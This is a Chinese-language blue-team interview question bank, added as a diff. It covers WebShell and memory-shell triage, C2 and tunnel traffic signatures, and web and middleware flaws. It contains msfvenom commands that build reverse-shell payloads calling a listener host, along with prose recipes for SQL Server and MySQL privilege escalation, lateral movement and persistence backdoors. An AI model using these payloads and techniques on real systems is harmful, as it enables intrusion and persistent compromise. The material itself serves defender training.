@@ -1,0 +1,266 @@
+# 护网蓝队面试题库（扩展面试经历补充内容）
+
+整理说明：本文件仅收录完整版中相对简单版新增或展开的内容；正文只做格式修正和错别字修正，不做重构。
+
+
+## 01｜应急响应与排查处置（最高优先）
+
+服务器排查 WebShell：
+1.先排查一下文件上传目录，排查一下关键字危险函数 eval、system、assert、bash等
+2.排查日志有没有明显的漏洞攻击行为，多看看POST方法以及看看有没有可疑的访问路径
+3.文件排查，看看/tmp目录等敏感目录下有没有可疑的文件，查看文件日期，进程分析看看有没有恶意进程对外连接
+4.查看端口，有没有外联IP、查看历史命令
+5.看一下中间件的error.log，是不是中间件代码漏洞导致的。
+
+排查内存马：
+1.看服务器web日志，看看有没有可疑的web访问日志，像Filter还有Listener类型的内存马，会有大量url请求路径相同参数不同
+的，或者页面不存在但是返回200的请求
+2.看一下是不是中间件代码漏洞导致代码执行注入内存马，看一下中间件的error.log日志有没有可疑的报错
+3.看看有没有类似哥斯拉、冰蝎特征的url请求，从流量特征上看看哥斯拉和冰蝎的内存马（哥斯拉和冰蝎的内存马注入流量特征与普通的WebShell流量特征基本吻合）
+4.看一下返回200的url路径看看Web目录下是不是真的存在文件，如果不存在大概率为内存马
+5.内存马就是代码驻留在内存中，本地无对应的class文件，所以检测Filter对应的ClassLoader目录下是否存在class文件
+（例如：Filter型的内存马：内存马的Filter是动态注册的，所以在web.xml中肯定没有配置，如果发现了在web.xml中不存在的Filter，那么这个Filter就很可疑了
+反序列化漏洞利用TemplatesImpl和BCEL执行任意代码  ，注意这两个类	）
+
+HFish 蜜罐
+
+
+## 02｜流量分析与恶意工具识别
+
+MSF 流量分析：
+
+基于Meterpreter模块下生成的后门加密的  文件头一致（MZ开头..........in Dos mode结尾一般为.exe的头部）
+MZ开头  Dos模式异常
+根据生成的上线后门位数的不同，32位跟64位的文件头部也不同
+根据协议的不同，tcp  http https   http协议：32位和64位的http协议返回包一致，UA 头不一定（Mozilla/5.0一定，后面的不一样），Connection和Cache-Control一致
+https协议的也会出现Client Hello  和 Server Hello  也会有JA3 和JA3S的特征值--根据操作系统 （跟CS类似）
+
+request 跟response返回的数据包格式一致
+变量连接  正向-反向  也会有不同2
+1、shell模式 明文传输
+msfvenom -p windows/x64/shell/reverse_tcp lhost=xx lport=6666 -f exe -o 6666.exe
+特征：从数据包明文中判断命令执行
+Meterpreter模式 HTTP
+msfvenom -p windows/Meterpreter/reverse_http lhost=xx lport=6667 -f exe -o 6667.exe
+msfvenom -p windows/Meterpreter/reverse_http lhost=xx lport=6668 -f exe -o 6668.exe
+
+-UA 头（版本决定）
+Mozilla/5.0 (
+
+特征：固定的数据包请求和返回模板（格式一致）
+request和response返回的数据包格式一致
+判断数据包的请求是不是固定的几个东西
+GET /xxx(不固定) HTTP/1.1
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 12.2; rv:97.0) Gecko/20100101 Firefox/97.0（固定的是Mozilla/5.0 (）
+Host: 47.94.236.117:6670
+Connection: Keep-Alive
+Cache-Control: no-cache
+
+HTTP/1.1 200 OK
+Content-Type: application/octet-stream
+Connection: Keep-Alive
+Server: Apache
+Content-Length: 176220（不固定）
+
+3、Meterpreter模式 HTTPS
+msfvenom -p windows/Meterpreter_reverse_https lhost=xx lport=6669 -f exe -o 6669.exe
+msfvenom -p windows/Meterpreter_reverse_https lhost=xx lport=6669 -f exe -o 6670.exe
+
+JA3/JA3S值：
+4d93395b1c1b9ad28122fb4d09f28c5e 652358a663590cfc624787f06b82d9ae
+15af977ce25de452b96affa2addb1036 2253c82f03b621c5144709b393fde2c9
+
+msfvenom -p windows/Meterpreter/reverse_http lhost=192.168.174.150 lport=7777 -f exe -o 7777.exe
+
+set payload windows/Meterpreter/reverse_http
+
+云函数判断流量特征：
+如果是stage,会有一个payload下载阶段,大小约为210kb,payload未解密之前间隔有大批量重复字符串(CS本身特征)
+未经魔改的云函数配置在stage下载阶段访问/bootstrap-2.min.js (配置文件特征),同时返回包有很大一串加密数据,且路径的ASCII之和与256取余计算值等于92(CS本身特征)
+未经魔改的云函数会访问/api/getit这样类似api的模式,可以重点关注(配置文件特征)
+云函数的Host是service-173y3w0z-xxxxxxxxxx.sh.apigw.tencentcs.com这样的格式,有点类似域前置,Host为白域名,可以着重注意Host为apigw.tencentcs.com格式的流量,
+如果业务部门没有这样的业务,特殊时期,可以直接封禁这个域名apigw.tencentcs.com(云函数特征)
+请求头中会有云函数的特有特征,如
+X-Request-Id: 请求的id
+X-Api-FuncName: 函数名
+X-Api-AppId: 对应账号但是不是账号
+X-Api-ServiceId: 服务id
+X-Api-HttpHost: 就是把AppID 账号id 还有腾讯云函数的域名放一起
+X-Api-Status: 200 返回值
+X-Api-UpstreamStatus: 200 返回值
+抓包看流量,通信的IP是腾讯云的CDN服务器IP
+反制手段
+批量上线钓鱼马
+从cs客户端可以看出,上线后的IP过一会就会自动变一次(云函数特性),一次性上线大量IP会让红队直接无法分辨(直接放同一个虚拟机都行,因为每次云函数的特性,所以每个心跳包
+都是一个新的请求,都会分配一个新IP)
+消耗云函数额度
+云函数隐藏C2 和 CDN很像,都有同一个弱点,就是访问是需要计费的,所以可以使用脚本把红队的额度跑掉就好,这样红队的所有马都无法上线
+工具 https://github.com/a1phaboy/MenoyGone
+虚假上线
+重放心跳包进行上线,但是红队无法执行任何命令
+截图举报
+收集好证据,主要是 Host名 X-Api-FuncName X-Api-AppId 这些带有明显云函数的特征的证据,(X-Api-AppId这个很重要)说明该人正在使用云函数对我司进行恶意攻击,请求对
+其暂时封禁.
+
+天蝎：
+1、X-Forwarded-For:
+2、User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36 Edg/89.0.774.57
+3、Content-Type: application/octet-stream
+
+FRP 流量特征：当客户端连接时会发送 version  os arch privilege_key RunID等一些明文信息
+可以通过use_encryption = true将 frpc 与 frps 之间的通信内容加密传输  设置 use_compression = true 对传输内容进行压缩  配置 tls_enable = true 来开启TLS加密传输
+（默认特征：FRP 建立 TLS 连接的第一个字节为 0x17）
+SQL Server 报错注入：通过利用一些报错注入的函数报错，在返回的报错信息中存在SQL语句的结果（比如使用convert()函数进行类型转换时，如果类型转换失败就会报错）
+常见报错注入函数：convert（把日期转换为新数据类型的函数）、quotename（用来加中括号隔开的）、stuff（表中列的内容横向输出）
+隧道流量特征：
+DNS隧道流量特征：正常的DNS会话数据包一般两个，DNS隧道的数据包个数3个。DNS隧道会把隐蔽信息封装在请求字段域名中，传输过程中会尽可能
+携带私密信息，造成DNS隧道流量域名字段中子域名个数较多、域名长度均值较长（子域名个数、子域名熵值、长度均值都比正常DNS流量的大）、DNS隧道工具更喜欢使用
+不常见的记录类型来封装信息（选用是否为常用资源类型、资源记录字段长度2个特征）
+DNS协议通常使用UDP报文传输，由于DNS隧道采用中继模式时，受控端会一直向DNS服务器发送心跳包保持连接，这会使DNS协议字段格式损坏、是报文完整性缺失，判断
+会话中UDP报文是否有空隙作为识别特征
+正常DNS流量，Transaction ID是随机生成的，而对于DNS隧道流量，由于其数据包较多，每个报文的Transaction ID可能会呈现出一定规律性，因此将Transaction ID是否
+随机作为识别特征
+DNSlog 原理：DNSlog就是DNS的日志，DNS在域名解析的时候会留下域名和解析IP的记录，DNSlog利用这一过程，记录每个DNS查询请求和相应的响应信息，包括请求的
+域名、查询类型、查询的IP地址以及响应的IP地址等
+
+隧道技术：
+DNS隧道：（利用nslookup判断DNS协议出不出网）大部分防火墙等安全设备不会对DNS流量进行拦截过滤，可以将其他协议封装到DNS协议中传输
+（在不出网主机上解析一个构造的恶意域名，本地DNS服务器无法解析就会迭代查询的方式通过互联网定位到所查询域的DNS服务器，还查不到就到提前构造
+好的恶意域名对应的DNS服务器上，和不出网主机进行传输）
+ICMP隧道：防火墙限制其他协议但是并没限制ICMP协议时（可以利用ping命令判断ICMP协议出不出网）可以利用Pingtunnel等工具把TCP协议封装成ICMP协议
+进行转发传输（CS上线）（使用方法：攻击机开启pintunnel服务端，不出网主机把本机的6666端口流量转发至攻击机的7777上,CS生成本地6666端口的木马，
+然后攻击机监听攻击机地址的7777端口）
+SMB隧道：利用探测到不出网主机开放445端口，利用密码喷射或者已知口令情况下直接正向SMB横向移动拿下
+
+DGA：域名生成算法，生成大量随机域名用来作DNS隧道或用来连接C2服务器
+生成的随机性较高的域名,此类域名往往被攻击者用于构建自己的恶意软件基础设施，用于绕过安全产品的黑名单,从而规避IPS和防火墙的拦截以建立C2链接或DNS通道传输。
+基于注册状态进行检测  （主要是通过域名在商业平台注册的情况评判，例如注册时间不超过一周的新域名· 通配符域名）
+基于威胁情报进行检测 主要通过威胁情报平台和DGA数据集进行检测主要用于检测已知的DGA域名
+基于熵检测，通常情况下，基于随机算法生成的DGA域名有比正常域名更高的熵，可以通过熵的大小分类DGA域名
+
+
+## 03｜Web 漏洞、框架中间件与绕过
+
+sqlmap -m 参数用于指定文件批量检测
+sqlmap怎么看payload   sqlmap --payloads
+布尔盲注怎么判断攻击成功：可以比较请求页面的状态（成功的和失败的不一致）、通过时间延迟来导致响应时间延迟、通过页面报错信息
+
+二次注入：就是把恶意的SQL注入语句先存储到数据库中，然后第二次注入把第一次存储在数据库中的内容拿出来的时候再进行恶意的注入
+在第一次进行数据库插入数据的时候，使用了 addslashes 、MySQL_escape_string、mysql_real_escape_string等函数对其中的特殊字符进行了转义，但是addslashes有一个
+特点就是虽然参数在过滤后会添加 “\” 进行转义，但是“\”并不会插入到数据库中，在写入数据库的时候还是保留了原来的数据。
+
+Fastjson有哪些常见特征：
+判断Fastjson：使用报错回显，对格式要求比较严格，POST提交内容输一个大括号看返回信息如果是Fastjson返回包会存在
+Fastjson在解析json对象时如果没有对type字段安全验证的话可以利用RMI连接加载远程服务器上（开启web服务）的恶意类，进而实行远程代码执行
+
+Fastjson不出网怎么利用：
+可以利用Apache-BCEL，引入Tomcat的依赖，结合Tomcat-dbcp这个类（反序列化时会调用getConnection（）方法），传入经过BCEL协议编码过
+的恶意类，在Fastjson反序列化方法中调用set方法来执行任意代码
+
+JNDI 注入中常用的RMI服务以及LDAP服务都会受到JDK版本的影响
+JDK 6u45、7u21之后：java.RMI.server.useCodebaseOnly的默认值被设置为true   RMI服务被禁止；可利用LDAP服务
+JDK 6u211、7u201、8u191之后：增加了com.sun.jndi.LDAP.object.trustURLCodebase选项，默认为false     LDAP服务被禁止
+
+框架漏洞：
+Spring 框架漏洞：远程命令执行、Spring Boot未授权访问、Spring Cloud 目录遍历
+Struts框架漏洞：S系列的漏洞，处理action的时候没有对用户输入进行充分验证和过滤，攻击者可以通过构造恶意的OGNL表达式来执行任意代码，从而导致代码执行
+ThinkPHP框架漏洞：代码执行、日志泄露、数据库信息泄露、信息泄露等漏洞
+Shiro框架漏洞：反序列化漏洞
+
+中间件漏洞：IIS解析漏洞，6.x默认不解析；以及后面的内容，相当于；截断，文件夹解析漏洞，*.asp/目录下的所有文件当成Asp解析
+PUT任意文件写入漏洞，短文件名漏洞，存在的短文件名会返回404，不存在的返回400，可以暴力猜解
+Apache：解析漏洞，从最右边向左边解析后缀、HTTPD换行解析漏洞，无法上传php文件时抓包在最后一个p后面，0d前面加上0a，0a0d换行   目录遍历漏洞：
+Nginx：文件解析漏洞  在1.jpg后面加/x.php,如1.jpg/x.php,当成php解析   目录遍历漏洞
+Tomcat：弱口令漏洞和部署war包getshell、AJP协议文件读取漏洞、PUT文件上传漏洞
+Weblogic：弱口令漏洞、反序列化漏洞（把Content-type=text/xml加在数据包中，构造恶意的XML数据解析达到代码执行反弹shell）、文件读取漏洞、部署war包getshell、
+未授权访问漏洞、
+JBoss：未授权访问漏洞然后后台进行文件上传漏洞、反序列化漏洞
+
+redis主从复制：Redis主从复制,就是说现在有多台Redis服务器，我们把他们分为master（主节点）和slave（从节点），而主从复制呢就是将 master的数据复制到 slave上面，
+且数据的复制是单向的，不能从 slave复制到master
+原因：单个节点的Redis不能保证高可用、并且如果Redis宕机后用户使用会受到影响。单机版Redis内存会达到峰值、效率不高
+主从复制的作用
+数据冗余：主从复制实现了数据的热备份，是持久化之外的一种数据冗余方式。
+故障恢复：当主节点出现问题时，可以由从节点提供服务，实现快速的故障恢复。
+负载均衡：在主从复制的基础上，配合读写分离，可以由主节点提供写服务，由从节点提供读服务（即写Redis数据时应用连接主节点，读Redis数据时应用连接从节点），
+分担服务器负载；尤其是在写少读多的场景下，通过多个从节点分担读负载，可以大大提高Redis服务器的并发量。
+高可用：主从复制还是哨兵和集群能够实施的基础，因此说主从复制是Redis高可用的基础。
+Redis主从复制getshell：在Redis 4.x之后，Redis新增了模块功能，通过外部拓展，可以实现在Redis中实现一个新的Redis命令，通过写C语言编译并加载恶意的.so文件，达到代码执行的目的
+
+CDN绕过：通过子域名，例如有的只配置了www.a.com，没有配置a.com的
+有的提供忘记密码发邮件，通过邮件服务获取IP地址
+使用国外的IP地址获取；例如非洲的那边都没有CDN节点
+多地ping判断
+扫描看看有没有遗留文件或泄露文件，例如phpinfo
+利用工具fuckcdn
+使用黑暗引擎
+
+XFF是用来识别通过HTTP代理或负载均衡方式连接到Web服务器的客户端最原始的IP地址的HTTP请求头字段。
+ 代表了HTTP的请求端真实的IP（利用：伪装本地服务器进行IP地址欺骗，绕过服务器过滤类似127.0.0.1 192.168.1.1  XFF头注入：服务器端会对XFF信息进行记录，但没有过滤
+，写一些SQL注入语句在XFF中）
+
+
+## 04｜提权、横向移动、域与持久化
+
+SQL Server提权有哪些方法：
+1.首先判断xp_cmdshell是否存在。若xp_cmdshell未开启，可以利用sp_configure重新开启。利用xp_cmdshell下载payload上线（如果xp_cmdshell被删除了，可以上传xplog70.dll进行恢复）
+2.sp_oacreate提权，xp_cmdshell被删除时，使用sp_oacreate。
+3.使用SQL Server 沙盒提权
+
+4.数据库差异备份写WebShell，SQL Server里dbo和sa都有备份数据库权限，可以把数据库备份成asp、php文件，通过SQL Server的备份数据库功能生成木马。不过得有db_owner权限，还得知道Web目录的绝对路径
+5.日志差异备份写WebShell，利用备份的过程写入一句话木马
+6.修改注册表，来劫持粘滞键（连续按5次shift出来的 那个功能）
+
+MySQL提权：（先判断MySQL版本（用来判断udf文件写入位置） 最好是root权限 看MySQL安装位置  看secure-file-priv有没有开启目录限制，限制只能在哪个目录下）MySQL
+配置文件secure_file_priv项设置为空，（如果为NULL或/tmp/等指定目录，即无法自定义udf文件导出位置，则无法利用）
+UDF提权（自定义函数提权）、MOF、反弹shell、定时任务
+into_outfile写shell、日志写shell
+数据库不支持外联的话：可以利用建立代理解决不支持外联（利用已知web权限建立代理，然后通过代理连接数据库（等同于本地连接））
+或者利用已知权限执行SQL语句开启外连（让数据库支持外联）
+
+委派：非约束性委派、约束性委派、基于资源的约束性委派
+非约束性委派：当域内用户访问服务A时，如果服务A开启了非约束性委派，那么域内用户的TGT(凭据)会保留在服务A的内存中（lsass.exe）中，服务A可以利用该票据访问
+该域内用户能访问的任何服务
+约束委派：引入了S4U,S4U支持的两个子协议S4U2Self和S4U2proxy，这两个协议可以替代任何用户从KDC请求票据，前者代表自身请求的ST
+，后者可以用用户名义请求其他服务ST，约束委派限制了S4U2proxy扩展的范围.
+基于资源的约束性委派：机器自身可以设置委派权限，机器自身可以决定谁可以被委派来控制自身（机器自身可以直接在自己的账户上配置
+msDS-AllowedToActOnBehalfOfOtherIdentity属性来设置RBCD）
+通过域用户添加一个机器账户，通过S4U2Self得到的ST服务票证是不可被转发的，而S4U2Proxy的作用就是将可转发的ST票据转发到其他服务进行委派认证的，但是在基于
+资源的约束委派过程中，不可转发的ST仍可以通过S4U2Proxy转发到其他服务进行委派认证，并且最后还会返回一张可转发的ST服务票证，如果我们可以在服务2上配置允许
+服务1的资源约束委派，就可以通过服务1利用S4U2self向KDC请求用于访问自身的票据，在使用S4U2Proxy转发此票据去请求访问服务2的票据，最终就可以模拟任何用户去
+访问服务2了
+
+横向渗透思路：
+1.根据Windows版本，2012之前的mimikatz直接抓取明文密码 ，之后的就抓取NTLM hash 利用PTH进行横向
+             2.制作票据，利用PTT横向，抓取KDC密钥分发中心的krbgt用户的NTLM hash制作黄金票据
+3.利用Windows远程连接命令进行横向渗透，先建立IPC连接，然后以将木马程序复制到目标主机上
+4.利用Windows定时任务进行横向渗透，利用at等命令创建定时任务（也要看Windows版本），schtasks命令创建定时任务（也是先IPC连接，上传木马，定时任务执行木马
+反弹shell）
+5.创建Windows服务来进行横向渗透，先IPC连接，上传木马，SC命令创建服务绑定木马，然后启动服务，反弹shell上线
+6.利用WMI横向渗透，直接上工具Impacket
+7.利用SMB横向移动
+
+权限维持：
+
+Windows 权限维持：
+1.隐藏文件、添加隐藏账号、克隆账号、影子用户
+2.进程注入（主要注入到system进程中）、添加注册表开机自启动、定时任务执行
+3.WMI后门、DLL劫持（加载DLL时没有指定DLL的绝对路径，那么Windows会尝试进入指定目录里加载dll，可以在目录放置恶意的DLL使其加载））
+
+Linux 权限维持：
+1.创建隐藏文件、进程隐藏、添加后门账户、SSH公钥免密登录
+2.SSH软连接、计划任务反弹shell、OpenSSH后门
+
+
+## 05｜溯源、钓鱼与社会工程
+
+钓鱼邮件：
+1.先判断发件人地址（存在代发行为）
+查看邮件源码，看有没有指纹信息（发送邮件的工具或平台，类似GoPhish钓鱼工具）、发送IP地址、以及域名（根据域名寻找邮件服务器地址开始做渗透测试）
+可能存在个人的ID昵称用户名等（利用社工的手段进行攻击者画像）
+
+钓鱼邮件利用
+
+水坑攻击：攻击者判断出受害者常访问的网站作为目标，植入攻击代码到网站，等受害者访问该网站
+鱼叉攻击：针对特定人员或机构（类似政府、学校），伪装成受害者信任的合法发送者，诱骗受害者点击恶意链接或附件，窃取个人信息等（比如财务报表、放假通知安排、
+京东优惠券）
